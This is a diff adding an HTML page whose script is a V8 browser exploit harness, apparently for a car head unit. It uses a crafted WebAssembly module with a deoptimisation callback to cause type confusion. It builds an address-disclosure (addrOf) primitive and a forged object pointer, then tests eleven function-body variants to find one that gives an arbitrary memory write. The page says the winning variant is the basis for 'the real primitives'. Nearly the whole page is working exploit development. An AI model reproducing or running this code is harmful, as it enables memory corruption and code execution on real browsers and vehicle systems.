@@ -1,0 +1,218 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T12 — callee body shape sweep (module untouched)</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+ .bad{color:#ff5555} .hi{color:#ffd54f} .dim{color:#8b949e}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T12 - sweep the CALLEE BODY SHAPE only. The Wasm module is byte-identical to
+// T07.2.1 on purpose.
+//
+// Why this axis: two earlier attempts to change the module body itself
+//   T10 - removed the void signature entirely (two typed imports + drop)
+//   T11 - swapped to `global.get g ; call cb` instead of `call cb ; global.get g`
+// both made the 90 000-call warm-up path explode on the lab bench (>200 s and
+// >560 s versus ~15 s for the original), i.e. the exact instruction order
+// `call(env.callback, void) ; global.get g` is load-bearing for V8 inlining the
+// Wasm getter into `f`. Reshaping the module therefore cannot be used to test
+// anything on the vehicle.
+//
+// What CAN be varied without touching the module is `f` itself: it is an eval'd
+// JS function, and its body decides how the getter's result is held when the
+// deopt has to materialise it. T08 swept getter assignment and warm-up order;
+// this sweeps the callee body, which is a different axis.
+//
+// Baseline expectation from the lab is variant 1. Any variant that materialises
+// is immediately proven by writing into a string this page created.
+
+const out = document.getElementById("out");
+const log = (s, cls) => {
+  const el = document.createElement("span");
+  if (cls) el.className = cls;
+  el.textContent = "\n" + s;
+  out.appendChild(el);
+};
+const KEEP = [];
+const W = (() => { const m = /[?&]w=(\d+)/.exec(location.search);
+  const v = m ? parseInt(m[1], 10) : 90000; return (v > 0 && v <= 400000) ? v : 90000; })();
+// ?only=N 只跑第 N 个变体（1 起），便于在车机上分次跑
+const ONLY = (() => { const m = /[?&]only=(\d+)/.exec(location.search); return m ? parseInt(m[1], 10) : 0; })();
+const ADDR_TRIES = 4;
+
+// ---- Wasm module: identical bytes to T07.2.1 (do not touch) ----------------
+const wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+const wm = new WebAssembly.Module(wb);
+
+let salt = 0, hands = 0;
+
+function newHand() {
+  hands++;
+  const h = { armed: false, ap: null, ex: null };
+  const inst = new WebAssembly.Instance(wm, {
+    env: { callback: () => { if (h.armed) h.ap.deopt = 1; } }
+  });
+  h.ex = inst.exports;
+  KEEP.push(inst);
+  return h;
+}
+
+// address disclosure - the body that is known to work on the vehicle
+function addrHand(t) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+  const f = eval("(function af_" + (salt++) + "(o){return o.x;})");
+  const i = new A(), r = new B();
+  KEEP.push(A, B, f, i, r);
+  ex.g_ref.value = t;
+  ex.g_i64.value = 43n;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+  f(i);
+  h.armed = true;
+  const x = f(r);
+  return typeof x === "bigint" ? x : null;
+}
+
+function addrOf(t) {
+  for (let n = 0; n < ADDR_TRIES; n++) {
+    let a = null;
+    try { a = addrHand(t); } catch (e) { a = null; }
+    if (a) return a;
+  }
+  return null;
+}
+
+// the view: SAME warm-up shape as T07.2.1, only the callee body differs
+function viewHand(addr, bodySrc) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rr, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rl, configurable: true });
+  const f = eval("(function mf_" + (salt++) + "(o){" + bodySrc + "})");
+  const r = new A(), i = new B();
+  KEEP.push(A, B, f, r, i);
+  ex.g_ref.value = { ph: 1 };
+  ex.g_i64.value = addr;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+  f(r);
+  h.armed = true;
+  return f(i);
+}
+
+const VARIANTS = [
+  { name: "baseline  return o.x",                 src: "return o.x;" },
+  { name: "local     const v=o.x; return v",      src: "const v=o.x; return v;" },
+  { name: "two locals const v=o.x, w=v; return w",src: "const v=o.x, w=v; return w;" },
+  { name: "comma     return (0, o.x)",            src: "return (0, o.x);" },
+  { name: "bracket   return o['x']",              src: "return o['x'];" },
+  { name: "via array const a=[o.x]; return a[0]", src: "const a=[o.x]; return a[0];" },
+  { name: "via object const q={v:o.x}; return q.v", src: "const q={v:o.x}; return q.v;" },
+  { name: "ternary   const v=o.x; return v?v:v",  src: "const v=o.x; return v?v:v;" },
+  { name: "try       try{return o.x}catch(e){return null}", src: "try{return o.x}catch(e){return null;}" },
+  { name: "loop      read last of 4",             src: "let v; for(let k=0;k<4;k++){v=o.x} return v;" },
+  { name: "assign out function g(){};g.v=o.x;return g.v", src: "function g(){}; g.v=o.x; return g.v;" }
+];
+
+function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+try {
+  const o = {};
+  const R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const STR = "ABCDEFGH";
+  KEEP.push(o, R, STR);
+  const EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72);
+  const codesNow = () => { const a = []; for (let i = 0; i < STR.length; i++) a.push(STR.charCodeAt(i)); return a; };
+  const textOf = (a) => String.fromCharCode.apply(null, a);
+
+  log("T12 - callee body shape sweep (Wasm module byte-identical to T07.2.1)");
+  log("warm-up per hand : " + W + "    variants: " + VARIANTS.length + (ONLY ? ("  only=" + ONLY) : ""));
+  log("string before : \"" + textOf(codesNow()) + "\"");
+
+  const Ra = addrOf(R), Sa = addrOf(STR);
+  if (!Ra || !Sa) { log("NOT_REACHED: address disclosure unavailable (" + hands + " hands).", "bad"); throw 0; }
+  const Rt = Ra & ~1n, St = Sa & ~1n;
+  const fake = (Rt + 0xcn) | 1n;
+  log("addresses     : R=0x" + Rt.toString(16) + " string=0x" + St.toString(16));
+  log("fake address  : 0x" + fake.toString(16));
+
+  const val = 0x31B130;
+  function differsFromCopy(after) {
+    if (typeof after !== "string") return false;
+    if (after.length !== EXPECT.length) return true;
+    for (let i = 0; i < EXPECT.length; i++) if (after.charCodeAt(i) !== EXPECT.charCodeAt(i)) return true;
+    return false;
+  }
+
+  let anyConfirmed = "";
+  const MAX_ATTEMPTS = 10;   // fresh hand per attempt, exactly like T07.2.1
+
+  for (let vi = 0; vi < VARIANTS.length && !anyConfirmed; vi++) {
+    if (ONLY && (vi + 1) !== ONLY) continue;
+    const V = VARIANTS[vi];
+    log("");
+    log("variant " + (vi + 1) + ": " + V.name);
+
+    let trail = "", lastKind = "";
+
+    for (let attempt = 1; attempt <= MAX_ATTEMPTS && !anyConfirmed; attempt++) {
+      putPtr(R, "f0", 0x0007185Dn);
+      putPtr(R, "f1", 0x000007BDn);
+      putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+      putPtr(R, "f3", 0x09n);
+
+      let G = null, kind = "";
+      try {
+        G = viewHand(fake, V.src);
+        if (G === null) kind = "null";
+        else if (typeof G === "object") kind = "object";
+        else kind = typeof G;
+      } catch (e) { G = null; kind = "threw"; }
+
+      lastKind = kind;
+
+      if (kind === "object") {
+        let wrote = "?";
+        try { G[0] = val; wrote = "store ok"; } catch (e) { wrote = "store threw"; }
+        let after = null;
+        try { after = String(STR); } catch (e) {}
+        if (after !== null && differsFromCopy(after)) {
+          trail += "*";
+          log("  v" + (vi + 1) + " MATERIALISE + WRITE CONFIRMED  \"" + after + "\"", "hi");
+          anyConfirmed = V.name;
+          break;
+        }
+        trail += "o";
+        log("  attempt " + attempt + ": object, " + wrote + ", no effect on the string", "bad");
+        continue;
+      }
+
+      trail += (kind === "undefined") ? "." : (kind === "bigint" ? "b" : "?");
+    }
+
+    if (!anyConfirmed) {
+      log("  v" + (vi + 1) + " -> " + lastKind + "   trail: " + trail,
+          lastKind === "undefined" ? "dim" : "bad");
+    }
+  }
+
+  log("");
+  if (anyConfirmed) {
+    log("RESULT: MEMORY WRITE CONFIRMED", "hi");
+    log("  variant: " + anyConfirmed, "hi");
+    log("  => THIS callee body is the one to build the real primitives on", "hi");
+  } else {
+    log("RESULT: no callee body produced a materialise");
+    log("  every variant is listed above with what it actually returned");
+  }
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e), "bad");
+}
+</script>
